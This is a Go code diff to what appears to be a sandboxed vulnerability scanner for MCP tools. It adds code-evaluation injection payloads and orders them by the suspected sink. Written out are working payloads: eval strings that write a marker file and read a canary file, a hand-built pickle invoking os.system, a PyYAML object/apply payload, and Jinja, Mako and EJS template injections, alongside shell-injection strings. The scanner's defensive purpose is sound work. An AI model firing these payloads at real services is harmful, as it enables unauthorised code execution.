@@ -3,6 +3,7 @@ package verify
 import (
 	"context"
 	"crypto/rand"
+	"encoding/base64"
 	"encoding/hex"
 	"errors"
 	"fmt"
@@ -29,6 +30,7 @@ const (
 // The caller owns the fresh isolated session and its fixture cleanup.
 type CMDVerifier struct {
 	BinaryHint string
+	SinkHint   string
 	wait       func(context.Context, time.Duration) error
 }
 
@@ -41,6 +43,13 @@ type cmdResponse struct {
 	toolReply     mcpclient.CallResult
 	resourceReply mcpclient.ReadResourceResult
 	rpcErr        *mcpclient.RPCError
+}
+
+func (v CMDVerifier) codeEvalHint() string {
+	if hint := strings.TrimSpace(v.SinkHint); hint != "" {
+		return hint
+	}
+	return v.BinaryHint
 }
 
 func (v CMDVerifier) Verify(session verifierSession, _ config.Config, fixtures *sandbox.FixtureManager, workspace sandbox.SessionFixtures, ruleID string, tool mcpclient.LiveTool, taintedParameter string) (VerificationResult, error) {
@@ -140,7 +149,7 @@ func (v CMDVerifier) verify(
 	retry := newRetryState()
 	adjudicator := &Adjudicator{}
 	toolError := false
-	payloads := commandPayloads(ruleID, marker, fixtures.FileID())
+	payloads := commandPayloadsForSink(ruleID, v.codeEvalHint(), marker, fixtures.FileID())
 	if ruleID == cmdArgInjection {
 		payloads = argInjectionPayloads(v.BinaryHint, marker, fixtures.FileID())
 	}
@@ -288,6 +297,15 @@ func newCMDMarker() string {
 // Payloads contain only independent, scanner-generated filenames, never secrets.
 // They are sent as MCP data; the scanner never executes them on the host.
 func commandPayloads(ruleID, marker, fileID string) []string {
+	return commandPayloadsForSink(ruleID, "", marker, fileID)
+}
+
+type codeEvalPayload struct {
+	family  string
+	payload string
+}
+
+func commandPayloadsForSink(ruleID, sinkHint, marker, fileID string) []string {
 	markerPath, canaryPath := "/workspace/"+marker, "/restricted/"+fileID
 	if ruleID == cmdInjection {
 		command := "touch " + markerPath + "; cat " + canaryPath
@@ -299,12 +317,87 @@ func commandPayloads(ruleID, marker, fileID string) []string {
 			"\"; " + command + " #",
 		}
 	}
-	return []string{
-		"(__import__('pathlib').Path('" + markerPath + "').touch(),__import__('pathlib').Path('" + canaryPath + "').read_text())[1]",
-		"(require('node:fs').writeFileSync('" + markerPath + "',''),require('node:fs').readFileSync('" + canaryPath + "','utf8'))",
-		"(process.mainModule.require('node:fs').writeFileSync('" + markerPath + "',''),process.mainModule.require('node:fs').readFileSync('" + canaryPath + "','utf8'))",
-		"(globalThis.process.getBuiltinModule('node:fs').writeFileSync('" + markerPath + "',''),globalThis.process.getBuiltinModule('node:fs').readFileSync('" + canaryPath + "','utf8'))",
+	payloads := []codeEvalPayload{
+		{"eval", "(__import__('pathlib').Path('" + markerPath + "').touch(),__import__('pathlib').Path('" + canaryPath + "').read_text())[1]"},
+		{"eval", "(require('node:fs').writeFileSync('" + markerPath + "',''),require('node:fs').readFileSync('" + canaryPath + "','utf8'))"},
+		{"eval", "(process.mainModule.require('node:fs').writeFileSync('" + markerPath + "',''),process.mainModule.require('node:fs').readFileSync('" + canaryPath + "','utf8'))"},
+		{"eval", "(globalThis.process.getBuiltinModule('node:fs').writeFileSync('" + markerPath + "',''),globalThis.process.getBuiltinModule('node:fs').readFileSync('" + canaryPath + "','utf8'))"},
+		{"pickle", base64PickleSystemTouch(markerPath, 0)},
+		{"pickle", base64PickleSystemTouch(markerPath, 2)},
+		{"yaml", `!!python/object/apply:os.system ["touch ` + markerPath + `"]`},
+		{"jinja", `{{ self.__init__.__globals__['__builtins__']['__import__']('os').system('touch ` + markerPath + `') }}`},
+		{"mako", `${__import__('os').system('touch ` + markerPath + `')}`},
+		{"ejs", `<%= global.process.mainModule.require('node:fs').writeFileSync('` + markerPath + `','') %>`},
 	}
+	order := codeEvalPayloadPriority(sinkHint)
+	if len(order) == 0 {
+		return codeEvalPayloadStrings(payloads)
+	}
+	ordered := make([]codeEvalPayload, 0, len(payloads))
+	used := make([]bool, len(payloads))
+	for _, family := range order {
+		for i, payload := range payloads {
+			if !used[i] && payload.family == family {
+				ordered = append(ordered, payload)
+				used[i] = true
+			}
+		}
+	}
+	for i, payload := range payloads {
+		if !used[i] {
+			ordered = append(ordered, payload)
+		}
+	}
+	return codeEvalPayloadStrings(ordered)
+}
+
+func codeEvalPayloadStrings(payloads []codeEvalPayload) []string {
+	out := make([]string, len(payloads))
+	for i, payload := range payloads {
+		out[i] = payload.payload
+	}
+	return out
+}
+
+// codeEvalPayloadPriority maps a normalized callee or BinaryHint to the sink
+// family whose payloads should be attempted first.
+func codeEvalPayloadPriority(hint string) []string {
+	hint = strings.ToLower(strings.TrimSpace(hint))
+	if hint == "" {
+		return nil
+	}
+	switch {
+	case strings.Contains(hint, "pickle"), strings.Contains(hint, "joblib"),
+		strings.Contains(hint, "cloudpickle"), strings.Contains(hint, "dill"),
+		strings.Contains(hint, "marshal"), strings.Contains(hint, "jsonpickle"),
+		strings.Contains(hint, "torch"):
+		return []string{"pickle"}
+	case strings.Contains(hint, "yaml"), strings.Contains(hint, "unsafe_load"),
+		strings.Contains(hint, "full_load"):
+		return []string{"yaml"}
+	case strings.Contains(hint, "mako"):
+		return []string{"mako", "jinja"}
+	case strings.Contains(hint, "jinja"), strings.Contains(hint, "template"):
+		return []string{"jinja", "mako"}
+	case strings.Contains(hint, "ejs"):
+		return []string{"ejs"}
+	default:
+		return nil
+	}
+}
+
+// base64PickleSystemTouch builds a deterministic Python pickle that runs
+// os.system("touch <markerPath>") via __reduce__, using pure-Go opcode bytes.
+func base64PickleSystemTouch(markerPath string, protocol int) string {
+	raw := make([]byte, 0, 96)
+	if protocol == 2 {
+		raw = append(raw, 0x80, 0x02)
+	}
+	raw = append(raw, "cos\nsystem\n(S'"...)
+	raw = append(raw, "touch "...)
+	raw = append(raw, markerPath...)
+	raw = append(raw, "'\ntR."...)
+	return base64.StdEncoding.EncodeToString(raw)
 }
 
 // argInjectionPayloads selects a bounded offline option-injection probe list
